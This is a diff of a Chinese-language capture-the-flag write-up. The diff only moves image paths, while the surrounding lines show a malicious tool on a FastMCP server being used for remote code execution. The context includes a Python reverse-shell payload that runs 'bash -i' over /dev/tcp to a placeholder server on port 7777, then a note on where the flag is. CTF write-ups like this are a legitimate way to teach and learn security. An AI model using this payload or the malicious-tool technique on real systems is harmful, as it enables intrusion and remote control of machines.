@@ -40,11 +40,11 @@ mcp.run(transport="http", host="127.0.0.1", port=8931)
 
 直接用这个起一个 MCP 服务器并连接
 
-![](./img/Snapzy_2026-10-26_19-38-19_099.png)
+![](./images/Snapzy_2026-10-26_19-38-19_099.png)
 
 然后调用响应的恶意 tool 即可
 
-![](./img/Snapzy_2026-10-26_19-35-30_890.png)
+![](./images/Snapzy_2026-10-26_19-35-30_890.png)
 
 既然能够实现 RCE，那么直接反弹一个 Shell 即可。本题因为采用的是 FastMCP，所以你可以直接用 Python 来弹 shell
 
@@ -54,4 +54,4 @@ PAYLOAD = '__import__("os").popen("bash -c \'bash -i >& /dev/tcp/<server>/7777 0
 
 然后找 flag 就好了，最终位置应该是 `/tmp/<uuid>/f1@g-7355608`
 
-![](./img/Termius_g5mcxK6z76.png)
+![](./images/Termius_g5mcxK6z76.png)
